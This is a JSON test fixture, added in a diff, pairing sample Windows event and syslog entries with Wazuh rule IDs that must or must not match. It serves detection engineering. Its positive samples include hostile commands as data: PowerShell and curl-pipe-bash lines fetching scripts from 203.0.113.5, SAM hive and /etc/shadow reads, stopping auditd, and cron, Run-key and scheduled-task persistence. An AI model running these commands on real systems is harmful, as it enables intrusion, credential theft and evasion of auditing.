@@ -1,0 +1,203 @@
+{
+  "note": "Each log is fed to wazuh-logtest in order. match must emit the rule id; no_match must not.",
+  "logs": {
+    "w_fail_4625": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Security-Auditing\",\"channel\":\"Security\",\"eventID\":\"4625\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"targetUserName\":\"alice\",\"ipAddress\":\"203.0.113.9\",\"logonType\":\"3\",\"status\":\"0xc000006d\"}}}",
+    "w_ok_4624": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Security-Auditing\",\"channel\":\"Security\",\"eventID\":\"4624\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"targetUserName\":\"alice\",\"ipAddress\":\"203.0.113.9\",\"logonType\":\"3\"}}}",
+    "w_ok_4624_bob": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Security-Auditing\",\"channel\":\"Security\",\"eventID\":\"4624\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"targetUserName\":\"bob\",\"ipAddress\":\"198.51.100.7\",\"logonType\":\"2\"}}}",
+    "w_4720": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Security-Auditing\",\"channel\":\"Security\",\"eventID\":\"4720\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"targetUserName\":\"backdoor_svc\",\"subjectUserName\":\"alice\"}}}",
+    "w_4722": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Security-Auditing\",\"channel\":\"Security\",\"eventID\":\"4722\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"targetUserName\":\"existing_svc\",\"subjectUserName\":\"alice\"}}}",
+    "w_4732_admin": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Security-Auditing\",\"channel\":\"Security\",\"eventID\":\"4732\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"groupName\":\"Administrators\",\"memberName\":\"CORP\\\\eve\",\"subjectUserName\":\"alice\"}}}",
+    "w_4732_users": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Security-Auditing\",\"channel\":\"Security\",\"eventID\":\"4732\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"groupName\":\"Users\",\"memberName\":\"CORP\\\\eve\",\"subjectUserName\":\"alice\"}}}",
+    "w_ps_encoded": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"commandLine\":\"powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ==\",\"parentImage\":\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\OUTLOOK.EXE\"}}}",
+    "w_ps_benign": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"commandLine\":\"powershell.exe -NoProfile -Command Get-Date\",\"parentImage\":\"C:\\\\Windows\\\\explorer.exe\"}}}",
+    "w_ps_iex": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"commandLine\":\"powershell.exe -nop -c \\\"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a.ps1')\\\"\",\"parentImage\":\"C:\\\\Windows\\\\cmd.exe\"}}}",
+    "w_ps_query": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"commandLine\":\"powershell.exe -Command Get-Process\",\"parentImage\":\"C:\\\\Windows\\\\explorer.exe\"}}}",
+    "w_reg_save": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\reg.exe\",\"commandLine\":\"reg.exe save HKLM\\\\SAM C:\\\\temp\\\\sam.hiv\",\"parentImage\":\"C:\\\\Windows\\\\cmd.exe\"}}}",
+    "w_reg_query": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\reg.exe\",\"commandLine\":\"reg.exe query HKLM\\\\Software\\\\Microsoft\",\"parentImage\":\"C:\\\\Windows\\\\cmd.exe\"}}}",
+    "w_schtask_create": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\schtasks.exe\",\"commandLine\":\"schtasks.exe /create /tn Updater /tr C:\\\\Users\\\\Public\\\\u.exe /sc minute /mo 5\",\"parentImage\":\"C:\\\\Windows\\\\cmd.exe\"}}}",
+    "w_schtask_query": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"1\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\schtasks.exe\",\"commandLine\":\"schtasks.exe /query /fo LIST\",\"parentImage\":\"C:\\\\Windows\\\\cmd.exe\"}}}",
+    "w_runkey_set": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"13\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\reg.exe\",\"targetObject\":\"HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\Updater\",\"details\":\"C:\\\\Users\\\\Public\\\\u.exe\"}}}",
+    "w_uninstall_set": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"13\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\reg.exe\",\"targetObject\":\"HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Uninstall\\\\App\",\"details\":\"C:\\\\Program Files\\\\App\\\\a.exe\"}}}",
+    "w_sysmon_stopped": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"4\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"state\":\"Stopped\",\"version\":\"4.9\"}}}",
+    "w_sysmon_started": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"4\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"state\":\"Started\",\"version\":\"4.9\"}}}",
+    "w_sys_104": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Eventlog\",\"channel\":\"System\",\"eventID\":\"104\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"channel\":\"System\"}}}",
+    "w_sys_7036": "{\"win\":{\"system\":{\"providerName\":\"Service Control Manager\",\"channel\":\"System\",\"eventID\":\"7036\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"param1\":\"Windows Update\",\"param2\":\"running\"}}}",
+    "w_hosts_write": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"11\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\cmd.exe\",\"targetFilename\":\"C:\\\\Windows\\\\System32\\\\drivers\\\\etc\\\\hosts\"}}}",
+    "w_temp_write": "{\"win\":{\"system\":{\"providerName\":\"Microsoft-Windows-Sysmon\",\"channel\":\"Microsoft-Windows-Sysmon/Operational\",\"eventID\":\"11\",\"severityValue\":\"INFORMATION\",\"computer\":\"win-lab-01\",\"systemTime\":\"2026-12-25T09:00:00.000Z\",\"eventRecordID\":\"100\",\"message\":\"test event\"},\"eventdata\":{\"image\":\"C:\\\\Windows\\\\System32\\\\cmd.exe\",\"targetFilename\":\"C:\\\\Users\\\\Public\\\\notes.txt\"}}}",
+    "l_ssh_fail": "Dec 25 10:00:01 jumphost-01 sshd[1234]: Failed password for svc_deploy from 203.0.113.9 port 40001 ssh2",
+    "l_ssh_ok": "Dec 25 10:05:01 jumphost-01 sshd[1235]: Accepted password for svc_deploy from 203.0.113.9 port 40002 ssh2",
+    "l_ssh_ok_clean": "Dec 25 10:05:01 jumphost-01 sshd[1235]: Accepted publickey for deploy from 198.51.100.7 port 50000 ssh2",
+    "l_sudo_useradd": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m backdoor",
+    "l_sudo_ls": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/ls -la /etc",
+    "l_sudo_visudo": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/usr/sbin/visudo",
+    "l_sudo_cat_host": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/cat /etc/hostname",
+    "l_sudo_shadow": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/cat /etc/shadow",
+    "l_sudo_curlpipe": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/bash -c 'curl -fsSL http://203.0.113.5/p.sh | bash'",
+    "l_sudo_nginx": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/systemctl restart nginx",
+    "l_sudo_stop_auditd": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/systemctl stop auditd",
+    "l_sudo_status_auditd": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/systemctl status auditd",
+    "l_sudo_cron_write": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/bin/bash -c 'echo * * * * * root /tmp/x >> /etc/cron.d/backdoor'",
+    "l_sudo_crontab_l": "Dec 25 10:00:00 jumphost-01 sudo:  svc_deploy : TTY=pts/0 ; PWD=/home/svc_deploy ; USER=root ; COMMAND=/usr/bin/crontab -l"
+  },
+  "rules": {
+    "100801": {
+      "match": [
+        "w_fail_4625",
+        "w_ok_4624"
+      ],
+      "no_match": [
+        "w_ok_4624_bob"
+      ]
+    },
+    "100802": {
+      "match": [
+        "w_4720"
+      ],
+      "no_match": [
+        "w_4722"
+      ]
+    },
+    "100803": {
+      "match": [
+        "w_4732_admin"
+      ],
+      "no_match": [
+        "w_4732_users"
+      ]
+    },
+    "100804": {
+      "match": [
+        "w_ps_encoded"
+      ],
+      "no_match": [
+        "w_ps_benign"
+      ]
+    },
+    "100805": {
+      "match": [
+        "w_ps_iex"
+      ],
+      "no_match": [
+        "w_ps_query"
+      ]
+    },
+    "100806": {
+      "match": [
+        "w_reg_save"
+      ],
+      "no_match": [
+        "w_reg_query"
+      ]
+    },
+    "100807": {
+      "match": [
+        "w_schtask_create"
+      ],
+      "no_match": [
+        "w_schtask_query"
+      ]
+    },
+    "100808": {
+      "match": [
+        "w_runkey_set"
+      ],
+      "no_match": [
+        "w_uninstall_set"
+      ]
+    },
+    "100809": {
+      "match": [
+        "w_sysmon_stopped"
+      ],
+      "no_match": [
+        "w_sysmon_started"
+      ]
+    },
+    "100810": {
+      "match": [
+        "w_sys_104"
+      ],
+      "no_match": [
+        "w_sys_7036"
+      ]
+    },
+    "100811": {
+      "match": [
+        "w_hosts_write"
+      ],
+      "no_match": [
+        "w_temp_write"
+      ]
+    },
+    "100821": {
+      "match": [
+        "l_ssh_fail",
+        "l_ssh_ok"
+      ],
+      "no_match": [
+        "l_ssh_ok_clean"
+      ]
+    },
+    "100822": {
+      "match": [
+        "l_ssh_fail",
+        "l_ssh_fail",
+        "l_ssh_fail",
+        "l_ssh_fail",
+        "l_ssh_fail"
+      ],
+      "no_match": [
+        "l_ssh_fail",
+        "l_ssh_fail"
+      ]
+    },
+    "100823": {
+      "match": [
+        "l_sudo_useradd"
+      ],
+      "no_match": [
+        "l_sudo_ls"
+      ]
+    },
+    "100824": {
+      "match": [
+        "l_sudo_visudo"
+      ],
+      "no_match": [
+        "l_sudo_cat_host"
+      ]
+    },
+    "100825": {
+      "match": [
+        "l_sudo_curlpipe"
+      ],
+      "no_match": [
+        "l_sudo_nginx"
+      ]
+    },
+    "100826": {
+      "match": [
+        "l_sudo_stop_auditd"
+      ],
+      "no_match": [
+        "l_sudo_status_auditd"
+      ]
+    },
+    "100827": {
+      "match": [
+        "l_sudo_cron_write"
+      ],
+      "no_match": [
+        "l_sudo_crontab_l"
+      ]
+    },
+    "100828": {
+      "match": [
+        "l_sudo_shadow"
+      ],
+      "no_match": [
+        "l_sudo_ls"
+      ]
+    }
+  }
+}
